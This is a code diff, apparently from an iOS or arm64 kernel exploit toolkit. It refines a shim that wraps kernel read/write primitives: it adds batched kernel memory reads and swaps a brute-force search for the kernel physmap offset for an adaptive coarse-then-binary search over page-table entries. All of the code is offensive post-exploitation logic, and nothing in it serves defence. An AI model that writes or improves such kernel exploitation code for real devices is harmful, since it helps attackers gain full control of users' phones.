@@ -141,13 +141,7 @@ void snow_log(const char *fmt, ...) {
 
 /* ---- Primitives ---- */
 
-uint64_t shim_kread64(uint64_t kva) {
-    if (!gPrimitives.kreadbuf) return 0;
-    if (kva < 0xffffffc000000000ULL && kva != 0) return 0;
-    if (g_kread_count >= g_kread_limit) return 0;
-
-    g_kread_count++;
-
+static void rate_check(void) {
     static const uint32_t thresholds[] = {25, 50, 75, 90};
     for (int i = 0; i < 4; i++) {
         uint8_t bit = (uint8_t)(1u << i);
@@ -158,10 +152,26 @@ uint64_t shim_kread64(uint64_t kva) {
                      thresholds[i], g_kread_count, g_kread_limit);
         }
     }
+}
 
+uint64_t shim_kread64(uint64_t kva) {
+    if (!gPrimitives.kreadbuf) return 0;
+    if (kva < 0xffffffc000000000ULL && kva != 0) return 0;
+    if (g_kread_count >= g_kread_limit) return 0;
+    g_kread_count++;
+    rate_check();
     uint64_t val = 0;
     gPrimitives.kreadbuf(kva, &val, 8);
     return val;
+}
+
+static int shim_kreadbuf(uint64_t kva, void *buf, size_t size) {
+    if (!gPrimitives.kreadbuf) return -1;
+    if (kva < 0xffffffc000000000ULL && kva != 0) return -1;
+    if (g_kread_count >= g_kread_limit) return -1;
+    g_kread_count++;
+    rate_check();
+    return gPrimitives.kreadbuf(kva, buf, size);
 }
 
 void shim_kwrite64(uint64_t kva, uint64_t val) {
@@ -210,51 +220,66 @@ static int scan_for_physmap_globals(uint64_t lo, uint64_t hi,
     int total = (int)((hi - lo) / 8);
     int progress = 0, candidates = 0;
 
-    for (uint64_t a = lo; a < hi; a += 8) {
-        progress++;
-        if ((progress % 8192) == 0)
-            snow_log("[shim]   scan %d/%d (%d%%)",
-                     progress, total, (int)((uint64_t)progress * 100 / total));
+    #define SCAN_BLK 4
+    uint64_t blk[SCAN_BLK];
 
-        uint64_t v = shim_kread64(a);
-        if (v < 0xffffff8000000000ULL) continue;
-        if ((v & 0xFFF) != 0) continue;
+    for (uint64_t a = lo; a < hi; a += SCAN_BLK * 8) {
+        size_t chunk = (hi - a >= SCAN_BLK * 8) ? SCAN_BLK * 8 : (size_t)(hi - a);
+        int nvals = (int)(chunk / 8);
 
-        for (int d = -16; d <= 16; d++) {
-            if (d == 0) continue;
-            uint64_t na = a + d * 8;
-            if (na < lo || na >= hi) continue;
-            uint64_t nv = shim_kread64(na);
-            if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
-            if ((nv & 0xFFF) != 0) continue;
+        if (shim_kreadbuf(a, blk, chunk) != 0) {
+            progress += nvals;
+            continue;
+        }
 
-            uint64_t off = v - nv;
-            uint64_t test_kva = ttep_pa + off;
-            if (test_kva < 0xffffff8000000000ULL) continue;
+        for (int bi = 0; bi < nvals; bi++) {
+            progress++;
+            if ((progress % 8192) == 0)
+                snow_log("[shim]   scan %d/%d (%d%%)",
+                         progress, total, (int)((uint64_t)progress * 100 / total));
 
-            candidates++;
-            if (nv == dram_base) {
-                /* Validate: phystokv(ttep_pa) should contain valid L1 PTE */
-                uint64_t pte = shim_kread64(test_kva);
-                uint64_t pte_pa = pte & 0x0000FFFFFFFFF000ULL;
-                int valid = (pte & 3) && pte_pa >= dram_base &&
-                            pte_pa < dram_base + 0x800000000ULL;
-                snow_log("[shim]   BEST #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx PTE=%llx %s",
-                         candidates, (unsigned long long)a,
-                         (unsigned long long)v, (unsigned long long)nv,
-                         (unsigned long long)off, (unsigned long long)pte,
-                         valid ? "CONFIRMED" : "invalid");
-                *out_virt = v;
-                *out_phys = nv;
-                if (valid) return -1;
-            } else if (candidates <= 5) {
-                snow_log("[shim]   cand #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx",
-                         candidates, (unsigned long long)a,
-                         (unsigned long long)v, (unsigned long long)nv,
-                         (unsigned long long)off);
+            uint64_t v = blk[bi];
+            if (v < 0xffffff8000000000ULL) continue;
+            if ((v & 0xFFF) != 0) continue;
+
+            uint64_t addr = a + (uint64_t)bi * 8;
+
+            for (int d = -16; d <= 16; d++) {
+                if (d == 0) continue;
+                uint64_t na = addr + d * 8;
+                if (na < lo || na >= hi) continue;
+                uint64_t nv = shim_kread64(na);
+                if (nv < dram_base || nv >= dram_base + 0x800000000ULL) continue;
+                if ((nv & 0xFFF) != 0) continue;
+
+                uint64_t off = v - nv;
+                uint64_t test_kva = ttep_pa + off;
+                if (test_kva < 0xffffff8000000000ULL) continue;
+
+                candidates++;
+                if (nv == dram_base) {
+                    uint64_t pte = shim_kread64(test_kva);
+                    uint64_t pte_pa = pte & 0x0000FFFFFFFFF000ULL;
+                    int valid = (pte & 3) && pte_pa >= dram_base &&
+                                pte_pa < dram_base + 0x800000000ULL;
+                    snow_log("[shim]   BEST #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx PTE=%llx %s",
+                             candidates, (unsigned long long)addr,
+                             (unsigned long long)v, (unsigned long long)nv,
+                             (unsigned long long)off, (unsigned long long)pte,
+                             valid ? "CONFIRMED" : "invalid");
+                    *out_virt = v;
+                    *out_phys = nv;
+                    if (valid) return -1;
+                } else if (candidates <= 5) {
+                    snow_log("[shim]   cand #%d @ %llx: gVirt=%llx gPhys=%llx off=%llx",
+                             candidates, (unsigned long long)addr,
+                             (unsigned long long)v, (unsigned long long)nv,
+                             (unsigned long long)off);
+                }
             }
         }
     }
+    #undef SCAN_BLK
     return candidates;
 }
 
@@ -466,47 +491,81 @@ static int discover_physmap(void) {
                                            &best_virt, &best_phys);
     }
 
-    /* ==== Strategy 3: Brute-force physmap_offset ====
-     * Try offsets in 1GB steps; verify with 2 consecutive L1 PTEs.
-     * Refine with binary search (~20 reads). Only runs if S2 didn't confirm. */
+    /* ==== Strategy 3: Adaptive search for physmap_offset ====
+     * Coarse pass with 16GB step, then binary search with 1GB step.
+     * ~26 reads instead of ~350 linear. */
     if (scan_rc != -1 && !best_virt && ttep_pa) {
-        snow_log("[shim] S3: brute-force physmap_offset via root PT probe");
+        snow_log("[shim] S3: adaptive physmap_offset search");
 
         uint64_t off_lo = 0xfffffea000000000ULL;
         uint64_t off_hi = 0xffffff8000000000ULL;
-        uint64_t step3 = 0x40000000ULL;
-        int tries = 0, hits = 0;
+        uint64_t step_fine = 0x40000000ULL;
+        uint64_t step_coarse = step_fine * 16;
+        int tries = 0;
+        uint64_t coarse_hit = 0;
+        int found_coarse = 0;
 
-        for (uint64_t trial = off_lo; trial <= off_hi; trial += step3) {
+        for (uint64_t trial = off_lo; trial <= off_hi; trial += step_coarse) {
             uint64_t kva = ttep_pa + trial;
             if (kva < 0xffffffc000000000ULL) continue;
             uint64_t got = shim_kread64(kva);
             tries++;
-
             if (!got || !(got & 3)) continue;
             uint64_t pte_pa = got & 0x0000FFFFFFFFF000ULL;
             if (pte_pa < dram_base || pte_pa >= dram_base + 0x800000000ULL) continue;
 
             uint64_t got2 = shim_kread64(kva + 8);
-            int ok2 = (got2 & 3) && ((got2 & 0x0000FFFFFFFFF000ULL) >= dram_base);
-
-            snow_log("[shim] S3 HIT #%d: offset=%llx PTE[0]=%llx PTE[1]=%llx%s",
-                     hits, (unsigned long long)trial,
-                     (unsigned long long)got, (unsigned long long)got2,
-                     ok2 ? " (confirmed)" : "");
-            hits++;
-
-            if (ok2) {
+            tries++;
+            if ((got2 & 3) && ((got2 & 0x0000FFFFFFFFF000ULL) >= dram_base)) {
+                snow_log("[shim] S3 coarse HIT: offset=%llx PTE=%llx,%llx (%d reads)",
+                         (unsigned long long)trial,
+                         (unsigned long long)got, (unsigned long long)got2, tries);
                 g_physmap_offset = trial;
                 best_virt = trial + dram_base;
                 best_phys = dram_base;
-                snow_log("[shim] S3: physmap_offset = %llx (1GB-aligned, %d tries)",
-                         (unsigned long long)trial, tries);
                 goto physmap_found;
             }
+            coarse_hit = trial;
+            found_coarse = 1;
+            snow_log("[shim] S3 coarse single: offset=%llx PTE=%llx",
+                     (unsigned long long)trial, (unsigned long long)got);
         }
-        snow_log("[shim] S3: no confirmed PTE in %d tries (%d single-hits)",
-                 tries, hits);
+
+        if (found_coarse) {
+            uint64_t search_lo = (coarse_hit > step_coarse) ? coarse_hit - step_coarse : off_lo;
+            uint64_t search_hi = (coarse_hit + step_coarse <= off_hi) ? coarse_hit + step_coarse : off_hi;
+            snow_log("[shim] S3 refine: %llx..%llx step=%llx",
+                     (unsigned long long)search_lo, (unsigned long long)search_hi,
+                     (unsigned long long)step_fine);
+
+            uint64_t a = search_lo, b = search_hi;
+            while (b - a > step_fine) {
+                uint64_t mid = a + ((b - a) / step_fine / 2) * step_fine;
+                uint64_t kva = ttep_pa + mid;
+                if (kva < 0xffffffc000000000ULL) { a = mid + step_fine; tries++; continue; }
+                uint64_t got = shim_kread64(kva);
+                tries++;
+                if (got && (got & 3)) {
+                    uint64_t pp = got & 0x0000FFFFFFFFF000ULL;
+                    if (pp >= dram_base && pp < dram_base + 0x800000000ULL) {
+                        uint64_t got2 = shim_kread64(kva + 8);
+                        tries++;
+                        if ((got2 & 3) && ((got2 & 0x0000FFFFFFFFF000ULL) >= dram_base)) {
+                            snow_log("[shim] S3 refined: offset=%llx (%d reads)",
+                                     (unsigned long long)mid, tries);
+                            g_physmap_offset = mid;
+                            best_virt = mid + dram_base;
+                            best_phys = dram_base;
+                            goto physmap_found;
+                        }
+                        b = mid;
+                        continue;
+                    }
+                }
+                a = mid + step_fine;
+            }
+        }
+        snow_log("[shim] S3: not found in %d reads", tries);
     }
 
     if (!best_virt) {
